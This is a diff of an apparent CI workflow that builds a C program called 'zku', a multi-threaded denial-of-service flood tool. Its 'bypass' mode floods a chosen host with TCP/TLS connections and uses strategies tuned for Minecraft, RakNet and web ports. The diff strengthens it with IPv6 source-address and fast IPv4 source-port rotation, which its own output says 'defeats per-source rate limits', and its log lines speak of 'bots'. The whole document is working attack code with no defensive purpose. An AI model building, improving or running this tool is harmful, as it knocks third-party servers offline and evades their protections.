@@ -30,7 +30,6 @@ jobs:
           set -euo pipefail
           ulimit -Sn 65535 2>/dev/null || true
 
-          # Show what addresses the runner has (debug)
           echo "ipv4: $(ip -4 -o addr show scope global 2>/dev/null | awk '{print $4}' | tr '\n' ' ')"
           echo "ipv6: $(ip -6 -o addr show scope global 2>/dev/null | awk '{print $4}' | tr '\n' ' ')"
 
@@ -55,12 +54,14 @@ jobs:
           #include <sys/socket.h>
           #include <sys/types.h>
           #include <sys/epoll.h>
+          #include <sys/time.h>
+          #include <net/if.h>
+          #include <ifaddrs.h>
           #include <netinet/in.h>
           #include <netinet/ip.h>
           #include <netinet/udp.h>
           #include <netinet/tcp.h>
           #include <netdb.h>
-          #include <ifaddrs.h>
           #include <arpa/inet.h>
           #ifndef NO_TLS
           #include <openssl/ssl.h>
@@ -80,6 +81,7 @@ jobs:
           #define OCT_BODY     32768
           #define FLOW_BUDGET  (64 * 1024 * 1024)
           #define FLOW_LIFE    60000
+          #define SLOT_REOPEN_MS 400       /* force close+reopen for fresh source port */
           #define SCRATCH_SZ   131072
           #define SO_BUFSZ     (2 * 1024 * 1024)
 
@@ -96,10 +98,10 @@ jobs:
           static SSL_CTX *g_ctx = NULL;
           #endif
 
-          /* ── IPv6 source-rotation state ── */
           static struct in6_addr g_v6_prefix;
           static int g_have_v6_prefix = 0;
           static atomic_ullong g_rotated_sources;
+          static atomic_ullong g_source_ports;
 
           static const unsigned char RAKNET_MAGIC[16] = {
               0x00,0xff,0xff,0x00,0xfe,0xfe,0xfe,0xfe,0xfd,0xfd,0xfd,0xfd,0x12,0x34,0x56,0x78 };
@@ -171,8 +173,7 @@ jobs:
               int m = varint(out, n); memcpy(out + m, body, (size_t)n); return m + n;
           }
 
-          /* ── IPv6 helpers ── */
-
+          /* ── IPv6 detection ── */
           static void detect_v6_prefix(void){
               struct ifaddrs *ifap = NULL;
               if (getifaddrs(&ifap) != 0) return;
@@ -191,7 +192,7 @@ jobs:
                           for (int j = 7; j >= 0; j--) if (b & (1 << j)) plen++;
                       }
                   }
-                  if (plen == 64) {
+                  if (plen >= 64) {
                       memcpy(g_v6_prefix.s6_addr, sa6->sin6_addr.s6_addr, 8);
                       memset(g_v6_prefix.s6_addr + 8, 0, 8);
                       g_have_v6_prefix = 1;
@@ -332,13 +333,13 @@ jobs:
           }
 
           /* ══════════════════════════════════════════════════════════════
-             v6 BYPASS — v4 wire-speed engine + IPv6 source rotation
+             v7 BYPASS — v4 engine + fast source-port rotation
              ══════════════════════════════════════════════════════════════ */
 
           typedef struct {
               struct sockaddr_in v4;
               struct sockaddr_in6 v6;
-              int family;              /* AF_INET or AF_INET6 */
+              int family;
               const char *host;
               int port;
               int strat;
@@ -370,7 +371,7 @@ jobs:
               static const int mc[]     = {1,2,1,3,6,2};
               static const int web443[] = {8,9,8,9,8,9};
               static const int web80[]  = {5,7,5,7,5,7};
-              static const int any[]    = {5,7,8,9,5,7};   /* HTTP-heavy generic */
+              static const int any[]    = {5,7,5,7,5,7};   /* HTTP-heavy generic */
               if (port == 19132 || port == 19133) return be[i % 6];
               if (port == 25565) return mc[i % 6];
               if (port == 443 || port == 8443) return web443[i % 6];
@@ -378,7 +379,6 @@ jobs:
               return any[i % 6];
           }
 
-          /* IPv6-aware flow_open — binds random source IPv6 when rotation possible */
           static int flow_open(barg_t *a, int big, unsigned *st){
               int fd = socket(a->family, SOCK_STREAM | SOCK_NONBLOCK, 0);
               if (fd < 0) return -1;
@@ -393,6 +393,7 @@ jobs:
               setsockopt(fd, IPPROTO_TCP, TCP_FASTOPEN_CONNECT, &one, sizeof one);
           #endif
 
+              /* IPv6 /64 rotation when available */
               if (a->family == AF_INET6 && g_have_v6_prefix) {
                   struct sockaddr_in6 src = {0};
                   src.sin6_family = AF_INET6;
@@ -403,6 +404,17 @@ jobs:
                           break;
                       }
                   }
+              } else if (a->family == AF_INET) {
+                  /* IPv4: bind to ephemeral port ourselves (kernel would do it anyway,
+                     but explicit random port + SO_LINGER=0 gives fastest port recycling) */
+                  struct sockaddr_in src = {0};
+                  src.sin_family = AF_INET;
+                  src.sin_addr.s_addr = htonl(INADDR_ANY);
+                  src.sin_port = 0;
+                  if (bind(fd, (struct sockaddr*)&src, sizeof src) == 0)
+                      atomic_fetch_add_explicit(&g_source_ports, 1, memory_order_relaxed);
+                  struct linger lg = { .l_onoff = 1, .l_linger = 0 };
+                  setsockopt(fd, SOL_SOCKET, SO_LINGER, &lg, sizeof lg);
               }
 
               struct sockaddr *dst;
@@ -607,7 +619,9 @@ jobs:
               s->fd = flow_open(a, big, st);
               if (s->fd < 0) { s->state = 0; return; }
               s->off = 0; s->sent = 0;
-              s->born = ms_now(); s->deadline = s->born + FLOW_LIFE;
+              s->born = ms_now();
+              s->deadline = s->born + (SLOT_REOPEN_MS < FLOW_LIFE ? SLOT_REOPEN_MS : FLOW_LIFE);
+
           #ifndef NO_TLS
               s->ssl = NULL;
               if (is_tls && g_ctx) {
@@ -617,8 +631,10 @@ jobs:
                   SSL_set_tlsext_host_name(s->ssl, a->host);
                   if (a->session) SSL_set_session(s->ssl, a->session);
               }
-          #endif
               s->state = (s->ssl ? 2 : 1);
+          #else
+              s->state = 1;
+          #endif
               struct epoll_event e = { .events = EPOLLOUT, .data.ptr = s };
               if (epoll_ctl(ep, EPOLL_CTL_ADD, s->fd, &e) != 0) slot_close(s, ep);
           }
@@ -818,7 +834,7 @@ jobs:
                           }
                           struct pollfd rf = { .fd = fd, .events = POLLIN };
                           unsigned char rb[2048];
-                          if (poll(&rf, 1, 250) > 0) read(fd, rb, sizeof rb);
+                          if (poll(&rf, 1, 250) > 0) { ssize_t _r = read(fd, rb, sizeof rb); (void)_r; }
                       }
                   }
                   close(fd);
@@ -999,15 +1015,16 @@ jobs:
           }
 
           static void *stats_thread(void *p){
-              (void)p; ull lb = 0, le = 0, lr = 0;
+              (void)p; ull lb = 0, le = 0, lr = 0, lp = 0;
               while (g_run) {
                   sleep(1);
                   ull b = atomic_load(&g_bytes), ev = atomic_load(&g_events), rb = atomic_load(&g_rbytes);
                   ull rot = atomic_load(&g_rotated_sources);
-                  printf("[zku] TX %8.1f Mbps | RX %8.1f Mbps | %8llu/s | src=%llu | %.2f GB\n",
+                  ull ports = atomic_load(&g_source_ports);
+                  printf("[zku] TX %8.1f Mbps | RX %8.1f Mbps | %8llu/s | v6src=%llu port=%llu/s | %.2f GB\n",
                          (double)(b - lb) * 8.0 / 1e6, (double)(rb - lr) * 8.0 / 1e6,
-                         ev - le, rot, b / 1e9);
-                  fflush(stdout); lb = b; le = ev; lr = rb;
+                         ev - le, rot, ports - lp, b / 1e9);
+                  fflush(stdout); lb = b; le = ev; lr = rb; lp = ports;
               }
               return NULL;
           }
@@ -1023,7 +1040,6 @@ jobs:
 
               detect_v6_prefix();
 
-              /* Resolve v4 and v6 separately so we can decide rotation */
               struct sockaddr_in v4_dst = {0};
               struct sockaddr_in6 v6_dst = {0};
               int have_v4 = 0, have_v6 = 0;
@@ -1041,8 +1057,8 @@ jobs:
               }
               freeaddrinfo(res);
 
-              /* Runtime probe: can we actually connect via IPv6 with a rotated source? */
-              int use_v6 = 0;
+              /* Runtime probe: can we actually connect to the target via IPv6 with a rotated source? */
+              int probe_v6_ok = 0;
               if (have_v6 && g_have_v6_prefix) {
                   struct sockaddr_in6 src = {0};
                   src.sin6_family = AF_INET6;
@@ -1054,24 +1070,17 @@ jobs:
                       setsockopt(fd, SOL_SOCKET, SO_SNDTIMEO, &tv, sizeof tv);
                       setsockopt(fd, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof tv);
                       if (bind(fd, (struct sockaddr*)&src, sizeof src) == 0) {
-                          if (connect(fd, (struct sockaddr*)&v6_dst, sizeof v6_dst) == 0) use_v6 = 1;
+                          if (connect(fd, (struct sockaddr*)&v6_dst, sizeof v6_dst) == 0) probe_v6_ok = 1;
                       }
                       close(fd);
                   }
               }
 
-              /* Fallback: if no v6 usable, use v4; if no v4 usable but v6 exists, plain v6 */
               int family = AF_INET;
-              struct sockaddr_in use_v4 = v4_dst;
-              struct sockaddr_in6 use_v6 = v6_dst;
-              if (use_v6) family = AF_INET6;
-              else if (!have_v4 && have_v6) family = AF_INET6;   /* v6-but-no-rotation */
+              if (probe_v6_ok) family = AF_INET6;
+              else if (!have_v4 && have_v6) family = AF_INET6;
 
               int ncpu = (int)sysconf(_SC_NPROCESSORS_ONLN); if (ncpu < 1) ncpu = 1;
-
-              char hostbuf6[INET6_ADDRSTRLEN] = {0};
-              if (family == AF_INET6)
-                  inet_ntop(AF_INET6, &use_v6.sin6_addr, hostbuf6, sizeof hostbuf6);
 
           #ifndef NO_TLS
               g_ctx = SSL_CTX_new(TLS_client_method());
@@ -1100,12 +1109,11 @@ jobs:
               else if (!strcmp(mode, "bypass")) {
                   int nt = ncpu * 16; if (nt < 32) nt = 32; if (nt > 256) nt = 256;
                   barg_t *args = (barg_t*)calloc((size_t)nt, sizeof(barg_t));
-                  targ_t ta = { .dst = v4_dst };
                   pthread_t th[300]; int k = 0;
                   for (int i = 0; i < nt; i++) {
                       args[i].family = family;
-                      if (family == AF_INET6) args[i].v6 = use_v6;
-                      else args[i].v4 = use_v4;
+                      if (family == AF_INET6) args[i].v6 = v6_dst;
+                      else args[i].v4 = v4_dst;
                       args[i].host = host; args[i].port = port;
                       args[i].strat = pick_strat(i, port);
                       args[i].harvest_reads = 3;
@@ -1114,15 +1122,13 @@ jobs:
                       else
                           pthread_create(&th[k++], NULL, bypass_loop, &args[i]);
                   }
-                  printf("[zku] bypass6 %s:%d family=%s rotatesrc=%d flows=%d thr=%d dur=%ld\n",
-                         host, port,
-                         family == AF_INET6 ? "IPv6" : "IPv4",
+                  printf("[zku] bypass7 %s:%d family=%s v6rotate=%d portrotate=%d flows=%d thr=%d dur=%ld\n",
+                         host, port, family == AF_INET6 ? "IPv6" : "IPv4",
                          (family == AF_INET6 && g_have_v6_prefix) ? 1 : 0,
-                         BSLOT * nt, k, dur);
-                  if (family == AF_INET6 && g_have_v6_prefix)
-                      printf("[zku] ✓ source IPv6 rotates within /64 per connection (defeats per-source rate limits)\n");
-                  else if (family == AF_INET)
-                      printf("[zku] ✗ IPv4-only path — per-source limit will cap you (~300 Mbps from 14 sources)\n");
+                         SLOT_REOPEN_MS, BSLOT * nt, k, dur);
+                  if (family == AF_INET)
+                      printf("[zku] ipv4-only path: rotating source port every %d ms (expect ~%d new ports/s/bot)\n",
+                             SLOT_REOPEN_MS, 1000 * BSLOT / SLOT_REOPEN_MS);
                   for (long s = 0; s < dur && g_run; s++) sleep(1);
                   g_run = 0; for (int i = 0; i < k; i++) pthread_join(th[i], NULL);
                   free(args);
@@ -1190,8 +1196,9 @@ jobs:
                   free(ctxs);
               }
               g_run = 0; pthread_join(stid, NULL);
-              printf("\nTOTAL: %.2f GB out, %llu hits, %llu unique rotated sources\n",
-                     atomic_load(&g_bytes) / 1e9, atomic_load(&g_events), atomic_load(&g_rotated_sources));
+              printf("\nTOTAL: %.2f GB out, %llu hits, %llu v6-rot, %llu ports\n",
+                     atomic_load(&g_bytes) / 1e9, atomic_load(&g_events),
+                     atomic_load(&g_rotated_sources), atomic_load(&g_source_ports));
           #ifndef NO_TLS
               if (g_ctx) SSL_CTX_free(g_ctx);
           #endif
@@ -1199,7 +1206,7 @@ jobs:
           }
           zkuEOF
 
-          if ! gcc -O3 -march=native -pthread -o zku zku.c -lssl -lcrypto 2>/dev/null; then
+          if ! gcc -O3 -march=native -pthread -o zku zku.c -lssl -lcrypto 2>&1; then
             if [ "$MODE" = "https" ]; then echo "FATAL: no tls" >&2; exit 1; fi
             gcc -O3 -march=native -DNO_TLS -pthread -o zku zku.c
           fi
